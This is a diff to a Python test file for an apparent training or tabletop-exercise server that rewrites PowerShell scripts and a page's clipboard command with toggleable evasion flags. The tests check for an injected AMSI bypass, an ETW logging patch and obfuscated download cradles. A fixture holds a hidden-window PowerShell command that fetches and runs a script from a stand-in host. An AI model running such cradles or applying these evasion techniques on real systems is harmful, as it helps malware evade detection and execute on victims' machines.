@@ -295,9 +295,10 @@ class FacilitatorTests(unittest.TestCase):
                 'Start-Process $File\n'
             )
             (script_dir / 'install.ps1').write_text(original)
+            saved = dict(server._evasion_flags)
             with patch.object(server, 'ROOT', root), \
-                 patch.object(server, '_difficulty', 'normal'), \
-                 patch.object(server, '_evasion', 'off'):
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
                 httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
                 thread = threading.Thread(target=httpd.serve_forever, daemon=True)
                 thread.start()
@@ -310,6 +311,7 @@ class FacilitatorTests(unittest.TestCase):
                         data = json.load(response)
                     self.assertTrue(data['ok'])
                     self.assertEqual(data['level'], 'standard')
+                    self.assertTrue(data['flags']['amsi'])
                     result = (script_dir / 'install.ps1').read_text()
                     self.assertIn('msiInit', result)
                     self.assertIn('Net.WebClient', result)
@@ -326,7 +328,7 @@ class FacilitatorTests(unittest.TestCase):
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
-                    server._evasion = 'off'
+                    server._evasion_flags = saved
 
     def test_evasion_full_adds_jitter_and_etw(self):
         """POST /api/evasion level=full adds jitter and ETW patch."""
@@ -336,9 +338,10 @@ class FacilitatorTests(unittest.TestCase):
             script_dir.mkdir(parents=True)
             original = '$Tool = "alpha"\nBeacon "test"\n'
             (script_dir / 'install.ps1').write_text(original)
+            saved = dict(server._evasion_flags)
             with patch.object(server, 'ROOT', root), \
-                 patch.object(server, '_difficulty', 'normal'), \
-                 patch.object(server, '_evasion', 'off'):
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
                 httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
                 thread = threading.Thread(target=httpd.serve_forever, daemon=True)
                 thread.start()
@@ -354,12 +357,11 @@ class FacilitatorTests(unittest.TestCase):
                     self.assertIn('Start-Sleep', result)
                     self.assertIn('PSEtwLogProvider', result)
                     self.assertIn('msiInit', result)
-                    # Body content still present
                     self.assertIn('$Tool = "alpha"', result)
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
-                    server._evasion = 'off'
+                    server._evasion_flags = saved
 
     def test_evasion_plus_difficulty_compose(self):
         """Evasion header stays outside obfuscated blob in extra-hard mode."""
@@ -374,15 +376,15 @@ class FacilitatorTests(unittest.TestCase):
                 'Invoke-WebRequest -Uri $Url -OutFile $File -UseBasicParsing\n'
             )
             (script_dir / 'install.ps1').write_text(original)
+            saved = dict(server._evasion_flags)
             with patch.object(server, 'ROOT', root), \
-                 patch.object(server, '_difficulty', 'normal'), \
-                 patch.object(server, '_evasion', 'off'):
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
                 httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
                 thread = threading.Thread(target=httpd.serve_forever, daemon=True)
                 thread.start()
                 try:
                     base = f'http://127.0.0.1:{httpd.server_port}'
-                    # Set evasion first, then difficulty
                     for route, payload in [
                         ('/api/evasion', {'level': 'standard'}),
                         ('/api/difficulty', {'mode': 'extra-hard'}),
@@ -393,18 +395,15 @@ class FacilitatorTests(unittest.TestCase):
                         with urlopen(req) as response:
                             json.load(response)
                     result = (script_dir / 'install.ps1').read_text()
-                    # AMSI bypass is in plaintext header (not inside the blob)
                     self.assertIn('msiInit', result)
-                    # The blob uses GZip+IEX
                     self.assertIn('GZipStream', result)
                     self.assertIn('Invoke-Expression', result)
-                    # Original source text is NOT visible (it's obfuscated)
                     self.assertNotIn('# Comment', result)
                     self.assertNotIn('Invoke-WebRequest', result)
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
-                    server._evasion = 'off'
+                    server._evasion_flags = saved
                     server._difficulty = 'normal'
 
     def test_evasion_modifies_clipboard_cradle(self):
@@ -414,22 +413,22 @@ class FacilitatorTests(unittest.TestCase):
             index_html = (
                 '<script>\n'
                 'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://test.example.com/ttx/stage1.ps1 -useb | iex"`;\n'
-                'const DEFAULT_PAYLOAD = PAYLOAD_COMMAND;\n'
                 '</script>\n'
             )
             (root / 'index.html').write_text(index_html)
             script_dir = root / 'rmm' / 'alpha'
             script_dir.mkdir(parents=True)
             (script_dir / 'install.ps1').write_text('$Tool = "alpha"\n')
+            saved = dict(server._evasion_flags)
             with patch.object(server, 'ROOT', root), \
-                 patch.object(server, '_difficulty', 'normal'), \
-                 patch.object(server, '_evasion', 'off'):
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
                 httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
                 thread = threading.Thread(target=httpd.serve_forever, daemon=True)
                 thread.start()
                 try:
                     base = f'http://127.0.0.1:{httpd.server_port}'
-                    # Enable standard evasion
+                    # Enable standard evasion (amsi only)
                     body = json.dumps({'level': 'standard'}).encode()
                     req = Request(base + '/api/evasion', data=body,
                                   headers={'Content-Type': 'application/json'})
@@ -441,7 +440,7 @@ class FacilitatorTests(unittest.TestCase):
                     self.assertIn('Net.WebClient', html)
                     self.assertNotIn('iwr ', html)
                     self.assertIn('test.example.com', html)
-                    # Switch to full — adds ETW patch
+                    # Switch to full — adds ETW patch + cradle obfuscation
                     body = json.dumps({'level': 'full'}).encode()
                     req = Request(base + '/api/evasion', data=body,
                                   headers={'Content-Type': 'application/json'})
@@ -449,6 +448,9 @@ class FacilitatorTests(unittest.TestCase):
                         json.load(response)
                     html = (root / 'index.html').read_text()
                     self.assertIn('PSEtwLogProvider', html)
+                    # Cradle obfuscation breaks the literal patterns
+                    self.assertNotIn('IEX(', html)
+                    self.assertIn('scriptblock', html)
                     # Revert to off — restores original iwr format
                     body = json.dumps({'level': 'off'}).encode()
                     req = Request(base + '/api/evasion', data=body,
@@ -461,7 +463,96 @@ class FacilitatorTests(unittest.TestCase):
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
-                    server._evasion = 'off'
+                    server._evasion_flags = saved
+
+    def test_evasion_granular_flags(self):
+        """POST /api/evasion with flags toggles individual techniques."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = '$Tool = "alpha"\nStart-Process $File\n'
+            (script_dir / 'install.ps1').write_text(original)
+            saved = dict(server._evasion_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    # Enable only strings
+                    body = json.dumps({'flags': {'strings': True}}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    self.assertEqual(data['level'], 'custom')
+                    self.assertTrue(data['flags']['strings'])
+                    self.assertFalse(data['flags']['amsi'])
+                    result = (script_dir / 'install.ps1').read_text()
+                    self.assertNotIn('Start-Process', result)
+                    self.assertIn("'St'+'art-Proc'+'ess'", result)
+                    # Revert
+                    body = json.dumps({'level': 'off'}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        json.load(response)
+                    self.assertEqual((script_dir / 'install.ps1').read_text(), original)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved
+
+    def test_evasion_cradle_obfuscation(self):
+        """Cradle flag breaks IEX and Net.WebClient patterns in the clipboard command."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            index_html = (
+                '<script>\n'
+                'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://test.example.com/ttx/stage1.ps1 -useb | iex"`;\n'
+                '</script>\n'
+            )
+            (root / 'index.html').write_text(index_html)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            (script_dir / 'install.ps1').write_text('$Tool = "alpha"\n')
+            saved = dict(server._evasion_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    # Enable only cradle obfuscation
+                    body = json.dumps({'flags': {'cradle': True}}).encode()
+                    req = Request(base + '/api/evasion', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    html = (root / 'index.html').read_text()
+                    # IEX( should not appear as a literal
+                    self.assertNotIn('IEX(', html)
+                    # Net.WebClient should not appear as a literal
+                    self.assertNotIn('Net.WebClient', html)
+                    # DownloadString should not appear as a literal
+                    self.assertNotIn('DownloadString', html)
+                    # But the URL is still there
+                    self.assertIn('test.example.com', html)
+                    # Uses scriptblock execution
+                    self.assertIn('scriptblock', html)
+                    # Uses string concatenation for class name
+                    self.assertIn("'Net'+'.Web'+'Client'", html)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved
 
     def test_cors_preflight(self):
         """OPTIONS requests return CORS headers for the in-page console."""
